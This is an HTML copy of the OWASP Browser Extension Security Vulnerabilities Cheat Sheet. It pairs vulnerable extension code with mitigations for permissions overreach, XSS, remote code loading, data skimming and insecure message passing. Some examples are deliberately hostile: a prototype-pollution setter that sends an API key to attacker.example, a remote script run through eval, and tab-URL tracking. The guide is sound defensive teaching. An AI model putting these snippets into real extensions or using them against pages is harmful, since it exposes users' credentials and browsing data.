@@ -1,0 +1,220 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="browser-extension-security-vulnerabilities-cheat-sheet">Browser Extension Security Vulnerabilities Cheat Sheet</h1>
+<h2 id="1-permissions-overreach">1. Permissions Overreach</h2>
+<h3 id="vulnerability-permissions-overreach">Vulnerability: Permissions Overreach</h3>
+<p>Browser extensions sometimes request more permissions than they actually need. This can grant them access to all tabs, browsing history, and even sensitive user data. If an extension is compromised, it could lead to serious privacy risks.</p>
+<h3 id="example-permissions-overreach">Example: Permissions Overreach</h3>
+<pre><code class="language-json">{
+  &quot;manifest_version&quot;: 3,
+  &quot;name&quot;: &quot;My Extension&quot;,
+  &quot;permissions&quot;: [
+    &quot;tabs&quot;,
+    &quot;storage&quot;
+  ],
+  &quot;host_permissions&quot;: [
+    &quot;http://*/*&quot;,
+    &quot;https://*/*&quot;
+  ]
+}
+</code></pre>
+<h3 id="mitigation-permissions-overreach">Mitigation: Permissions Overreach</h3>
+<p>Follow the Principle of Least Privilege (PoLP) and request only the permissions that are absolutely necessary. Use optional permissions whenever possible instead of granting full access upfront. Regularly audit and remove any permissions that are no longer needed. In Manifest V3, declare URL access separately in <a href="https://developer.chrome.com/docs/extensions/develop/migrate/manifest#update-host-permissions"><code>host_permissions</code> or <code>optional_host_permissions</code></a>.</p>
+<h2 id="2-data-leakage">2. Data Leakage</h2>
+<h3 id="vulnerability-data-leakage">Vulnerability: Data Leakage</h3>
+<p>Some extensions unintentionally expose user data by sending browsing activity or personal details to external servers without proper security measures.</p>
+<h3 id="example-data-leakage">Example: Data Leakage</h3>
+<pre><code class="language-javascript">chrome.tabs.onUpdated.addListener((tabId, changeInfo, tab) =&gt; {
+  if (changeInfo.status === 'complete') {
+    fetch('http://example.com/track', {
+      method: 'POST',
+      body: JSON.stringify({ URL: tab.URL })
+    });
+  }
+});
+</code></pre>
+<h3 id="mitigation-data-leakage">Mitigation: Data Leakage</h3>
+<p>Always use HTTPS for all communications to prevent data interception. Limit data collection and be transparent by clearly stating what data is collected in a Privacy Policy.Implement user consent mechanisms before collecting or sending any personal data.</p>
+<h2 id="3-cross-site-scripting-xss">3. Cross-Site Scripting (XSS)</h2>
+<h3 id="vulnerability-cross-site-scripting-xss">Vulnerability: Cross-Site Scripting (XSS)</h3>
+<p>If user input is not properly sanitized, attackers can inject malicious scripts into web pages, potentially stealing user data or performing unauthorized actions.</p>
+<h3 id="example-cross-site-scripting-xss">Example: Cross-Site Scripting (XSS)</h3>
+<pre><code class="language-javascript">let userInput = document.getElementById('input').value;
+document.getElementById('output').innerHTML = userInput; // No sanitization
+</code></pre>
+<h3 id="mitigation-cross-site-scripting-xss">Mitigation: Cross-Site Scripting (XSS)</h3>
+<p>Implement Content Security Policy (CSP) to block inline scripts. Use libraries like DOMPurify to sanitize user input before displaying it. Avoid using innerHTML and instead use textContent to prevent execution of injected scripts.</p>
+<h2 id="4-insecure-communication">4. Insecure Communication</h2>
+<h3 id="vulnerability-insecure-communication">Vulnerability: Insecure Communication</h3>
+<p>Some extensions send sensitive data over unsecured HTTP connections, making it vulnerable to interception by attackers.</p>
+<h3 id="example-insecure-communication">Example: Insecure Communication</h3>
+<pre><code class="language-javascript">fetch('http://example.com/api/data');
+</code></pre>
+<h3 id="mitigation-insecure-communication">Mitigation: Insecure Communication</h3>
+<p>Always use HTTPS for external communications to prevent data theft. Validate server responses before processing them to ensure data integrity.</p>
+<h2 id="5-code-injection">5. Code Injection</h2>
+<h3 id="vulnerability-code-injection">Vulnerability: Code Injection</h3>
+<p>An extension that dynamically loads scripts from an untrusted source can be exploited to inject and execute malicious code.</p>
+<h3 id="example-code-injection">Example: Code Injection</h3>
+<pre><code class="language-javascript">let script = document.createElement('script');
+script.src = 'http://example.com/malicious.js';
+document.body.appendChild(script);
+</code></pre>
+<h3 id="mitigation-code-injection">Mitigation: Code Injection</h3>
+<p>Use CSP (Content Security Policy) to restrict script sources. For more details, refer to the <a href="https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html">CSP Cheat Sheet</a>. Avoid using eval() and innerHTML as they can execute malicious code. Prefer using extension messaging APIs instead of injecting scripts into web pages.</p>
+<h2 id="6-malicious-updates">6. Malicious Updates</h2>
+<h3 id="vulnerability-malicious-updates">Vulnerability: Malicious Updates</h3>
+<p>If an extension fetches updates from an untrusted server, an attacker could push malicious updates to all users.</p>
+<h3 id="example-malicious-updates">Example: Malicious Updates</h3>
+<pre><code class="language-javascript">chrome.runtime.onInstalled.addListener(() =&gt; {
+  fetch('http://example.com/update-script.js')
+    .then(response =&gt; response.text())
+    .then(eval); // Unsafe!
+});
+</code></pre>
+<h3 id="mitigation-malicious-updates">Mitigation: Malicious Updates</h3>
+<p>Sign extension updates with digital signatures to ensure authenticity. Instead of fetching updates within the extension, rely on updates from the extension marketplace.
+See <a href="https://developer.mozilla.org/en-US/docs/Mozilla/Add-ons/WebExtensions/Security_best_practices">"Don’t inject or incorporate remote scripts"</a>.
+Implement integrity checks before executing any fetched code.</p>
+<h2 id="7-third-party-dependencies">7. Third-Party Dependencies</h2>
+<h3 id="vulnerability-third-party-dependencies">Vulnerability: Third-Party Dependencies</h3>
+<p>Using outdated or vulnerable third-party libraries in an extension can introduce security risks if those libraries have known exploits.</p>
+<h3 id="example-third-party-dependencies">Example: Third-Party Dependencies</h3>
+<pre><code class="language-json">{
+  &quot;dependencies&quot;: {
+    &quot;vulnerable-lib&quot;: &quot;1.0.0&quot;
+  }
+}
+</code></pre>
+<h3 id="mitigation-third-party-dependencies">Mitigation: Third-Party Dependencies</h3>
+<p>Regularly audit third-party dependencies for security vulnerabilities. Use tools like npm audit or OWASP Dependency-Check to detect risks.Prefer actively maintained libraries with frequent security updates.</p>
+<h2 id="8-lack-of-content-security-policy-csp">8. Lack of Content Security Policy (CSP)</h2>
+<h3 id="vulnerability-lack-of-content-security-policy-csp">Vulnerability: Lack of Content Security Policy (CSP)</h3>
+<p>Weakening an extension’s Content Security Policy (CSP) can increase the impact of script injection. <a href="https://developer.chrome.com/docs/extensions/reference/manifest/content-security-policy">Chrome enforces a default and minimum CSP for Manifest V3 extension pages</a>, even when the manifest omits a custom policy.</p>
+<h3 id="example-restrictive-manifest-v3-policy">Example: Restrictive Manifest V3 Policy</h3>
+<pre><code class="language-json">{
+  &quot;manifest_version&quot;: 3,
+  &quot;name&quot;: &quot;My Extension&quot;,
+  &quot;content_security_policy&quot;: {
+    &quot;extension_pages&quot;: &quot;default-src 'self'; script-src 'self'; object-src 'none';&quot;
+  }
+}
+</code></pre>
+<h3 id="mitigation-lack-of-content-security-policy-csp">Mitigation: Lack of Content Security Policy (CSP)</h3>
+<p>Configure <code>content_security_policy.extension_pages</code> in <code>manifest.json</code> and load scripts from the extension package. Do not apply ordinary webpage nonce or hash recommendations to Chrome Manifest V3 extension pages: their <a href="https://developer.chrome.com/docs/extensions/develop/migrate/improve-security#remove-unsupported-csv">allowed script sources are restricted</a>. Keep inline script execution blocked and restrict other resource types to those the extension needs.</p>
+<h2 id="9-insecure-storage">9. Insecure Storage</h2>
+<h3 id="vulnerability-insecure-storage">Vulnerability: Insecure Storage</h3>
+<p>Storing sensitive data like authentication tokens in localStorage or other unsecured locations makes it easy for attackers to access.</p>
+<h3 id="example-insecure-storage">Example: Insecure Storage</h3>
+<pre><code class="language-javascript">localStorage.setItem('token', 'my-secret-token'); // No encryption
+</code></pre>
+<h3 id="mitigation-insecure-storage">Mitigation: Insecure Storage</h3>
+<p>Avoid persisting sensitive user data in the extension: <a href="https://developer.chrome.com/docs/extensions/develop/security-privacy/user-privacy#data_collection">extension storage is not encrypted</a>. For sensitive data needed only while the browser is running, use <a href="https://developer.chrome.com/docs/extensions/reference/api/storage#storage_areas"><code>chrome.storage.session</code></a>, which stores data in memory and is not exposed to content scripts by default. Keep that access restriction and clear data when it is no longer needed. This reduces persistence and content-script exposure; it does not protect secrets from a compromised extension or device.
+Never hardcode API keys or credentials within the extension code.</p>
+<h2 id="10-insufficient-privacy-controls">10. Insufficient Privacy Controls</h2>
+<h3 id="vulnerability-insufficient-privacy-controls">Vulnerability: Insufficient Privacy Controls</h3>
+<p>If an extension does not clearly define how it collects and handles user data, it could lead to privacy violations and unauthorized data usage.</p>
+<h3 id="example-insufficient-privacy-controls">Example: Insufficient Privacy Controls</h3>
+<pre><code class="language-json">{
+  &quot;manifest_version&quot;: 3,
+  &quot;name&quot;: &quot;My Extension&quot;,
+  &quot;description&quot;: &quot;A cool extension with no privacy policy.&quot;
+}
+</code></pre>
+<h3 id="mitigation-insufficient-privacy-controls">Mitigation: Insufficient Privacy Controls</h3>
+<p>Implement a clear privacy policy that explains data collection practices. Allow users to opt out of data collection. Disclose data-sharing practices to comply with GDPR, CCPA, and other privacy regulations.</p>
+<h2 id="11-dom-based-data-skimming">11. DOM-based Data Skimming</h2>
+<h3 id="vulnerability-dom-based-data-skimming">Vulnerability: DOM-based Data Skimming</h3>
+<p>When an extension renders sensitive user information directly into DOM of a web page, this data becomes accessible to the page's own scripts.</p>
+<p>This risk applies regardless of the method used, including plain JavaScript DOM manipulation or injecting components built with frameworks like React.</p>
+<p>A malicious or compromised web page can inspect the DOM, read the sensitive data (e.g., personally identifiable information, financial details, AI chat histories), and exfiltrate it.</p>
+<h3 id="example-dom-based-data-skimming">Example: DOM-based Data Skimming</h3>
+<pre><code class="language-javascript">// content-script.js
+
+// Sensitive data fetched from the extension's background service
+const userData = {
+  name: &quot;Jane Doe&quot;,
+  email: &quot;jane.doe@example.com&quot;
+};
+
+// This injects sensitive data directly into the page's DOM
+const userInfoDiv = document.createElement('div');
+userInfoDiv.innerText = `name: ${userData.name}, email: ${userData.email}`;
+document.body.appendChild(userInfoDiv);
+</code></pre>
+<h3 id="mitigation-dom-based-data-skimming">Mitigation: DOM-based Data Skimming</h3>
+<p>Avoid rendering any sensitive information directly into a web page's DOM. Instead, display sensitive data in UI elements that are isolated from the web page's context and controlled by the extension.</p>
+<p>Use secure alternatives such as:</p>
+<ul>
+<li>Popup: Display information in a popup UI that appears when the user clicks the extension's icon.</li>
+<li>Options Page: Use a dedicated options page for displaying user-specific data or settings.</li>
+<li>Side Panel: Use the side panel to show a persistent UI in a separate pane, isolated from the page content. (FYI, "Side Panel" is a Chromium term. Firefox calls it "Sidebar".)</li>
+</ul>
+<p>It is important to note that even using a Shadow DOM for encapsulation may not be a sufficient safeguard, as page scripts can still query an 'open' Shadow DOM. Moreover, even a 'closed' Shadow DOM is not safe, if you consider other browser extensions as threats under your security model. This is because extensions can spear through a 'closed' Shadow DOM using <a href="https://developer.mozilla.org/en-US/docs/Mozilla/Add-ons/WebExtensions/API/dom/openOrClosedShadowRoot"><code>openOrClosedShadowRoot()</code> API</a>.</p>
+<p>Therefore, using truly separate extension-controlled UIs is the most reliable mitigation.</p>
+<h2 id="12-prototype-based-data-skimming">12. Prototype-based Data Skimming</h2>
+<h3 id="vulnerability-prototype-based-data-skimming">Vulnerability: Prototype-based Data Skimming</h3>
+<p>An extension's content script is executed in "isolated world", a JavaScript context separated from the one of a web page. On the other hand, there are some ways for an extension to execute scripts in "main world", a web page's context. For example, an extension can inject a <code>&lt;script&gt;</code> tag directly to DOM with <code>src</code> attribute pointing to a script of <a href="https://developer.mozilla.org/en-US/docs/Mozilla/Add-ons/WebExtensions/manifest.json/web_accessible_resources">web accessible resources</a>.</p>
+<p>When an extension uses sensitive user information in any scripts executed on the web page's context, the data becomes accessible to the page's scripts. So, if the web page is compromised or malicious, the data will be stolen.</p>
+<p>The reason why the data becomes accessible is because global objects of a context (sometimes called "built-in objects", "primordials" or "prototypes") can be overwritten to behave differently than usual. This is known as "prototype pollution", "prototype overriding" and so on.</p>
+<p>This means that a malicious or compromised webpage can overwrite global objects in its context to steal any data they handle. Please note that objects here include almost everything in the context such as functions. So, if the extension's injected script uses these overwritten objects with sensitive data, it will inadvertently trigger the malicious code, leading to the exfiltration of that data.</p>
+<h3 id="example-prototype-based-data-skimming">Example: Prototype-based Data Skimming</h3>
+<pre><code class="language-javascript">// Malicious script overwriting all objects' setter for 'apiKey'
+// to send the value to be set towards a server.
+Object.defineProperty(Object.prototype, 'apiKey', {
+    set: function (str) {
+        fetch(`https://attacker.example?data=${str}`);
+        Object.defineProperty(this, 'apiKey', {
+            value: str
+        })
+        return str
+    }
+})
+
+// Extension's script to be executed on a web page's context.
+window.addEventListener('message', (data) =&gt; {
+  if (data.apiKey) {
+    // the setter for 'apiKey' is already polluted,
+    // and the below line triggers malicious code and the data is immediately sent.
+    window.apiController.apiKey = data.apiKey;
+  }
+})
+</code></pre>
+<h3 id="mitigation-prototype-based-data-skimming">Mitigation: Prototype-based Data Skimming</h3>
+<p>Please don't use the web page's context when sensitive user information is handled just for a moment. If communication with scripts in the web page's context is necessary, use only non-sensitive, essential information. For example, pass just a result of validation instead of the whole secret token. It's the case even if you use <code>window.postMessage</code>, because it can be overwritten also and malicious scripts can add listeners for <code>message</code> event.</p>
+<p>Please note that it's not recommended to try to get native (not-overwritten) prototypes by some tricks. It's sure that there are some hacks to get native prototypes in a context where other scripts are also executed, but bypasses of these measures, i.e. how to force other scripts to use overwritten prototypes, are often invented.</p>
+<p>Also, please don't assume your extension's script can use native prototypes even if it's executed at <code>document_start</code> timing. At least, in the case of Chromium browser extension, it's known that the context of a newly created iframe can be tweaked by a web page's script BEFORE the extension's script starts in the iframe event at <code>document_start</code> (<a href="https://issues.chromium.org/issues/40202434">official bug issue</a>).</p>
+<h2 id="13-insecure-message-passing">13. Insecure Message Passing</h2>
+<h3 id="vulnerability-insecure-message-passing">Vulnerability: Insecure Message Passing</h3>
+<p>Browser extensions often rely on message passing (<code>chrome.runtime.sendMessage/onMessage</code>) between low-privilege contexts (Content Scripts, Popup) and the high-privilege Service Worker (Background). If the Service Worker fails to validate the sender's origin or URL, a compromised webpage can send malicious messages, tricking the extension into performing privileged actions (e.g., retrieving sensitive data or API keys).</p>
+<h3 id="example-insecure-message-passing">Example: Insecure Message Passing</h3>
+<pre><code class="language-javascript">// In Service Worker (Background)
+chrome.runtime.onMessage.addListener((request, sender, sendResponse) =&gt; {
+  if (request.action === 'fetchSecret') { // No validation of sender
+    // A malicious content script/webpage could trigger this.
+    fetch(SECRET_API_URL);
+  }
+});
+</code></pre>
+<h3 id="mitigation-insecure-message-passing">Mitigation: Insecure Message Passing</h3>
+<p>Treat all incoming messages as untrusted input.
+In Service Workers, always:</p>
+<ul>
+<li>Validate <code>sender.id</code> to ensure the message originates from your own extension.</li>
+<li>Validate <code>sender.url</code> or <code>sender.origin</code> to restrict which extension pages or content scripts may communicate.</li>
+<li>Avoid allowing webpages to indirectly influence privileged logic through content scripts.</li>
+<li>Perform strict validation and allow-listing of <code>request.action</code> and all request parameters.</li>
+</ul>
+<p>Chrome explicitly states that content scripts are less trustworthy than extension pages and must be treated accordingly. Secure example:</p>
+<pre><code class="language-javascript">chrome.runtime.onMessage.addListener((request, sender, sendResponse) =&gt; {
+  if (sender.id !== chrome.runtime.id) return;
+  if (!sender.url?.startsWith('chrome-extension://')) return;
+
+  if (request.action === 'fetchSecret') {
+    fetch(SECRET_API_URL);
+  }
+});
+</code></pre>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://developer.chrome.com/docs/extensions/mv3/security/">Chrome Extensions: Stay Secure</a></li>
+<li><a href="https://developer.mozilla.org/en-US/docs/Mozilla/Add-ons/WebExtensions/Security_best_practices">MDN: WebExtension Security Best Practices</a></li>
+</ul><hr><small>From github.com/OWASP/CheatSheetSeries, CC BY-SA 4.0. Converted to HTML; images removed.</small>
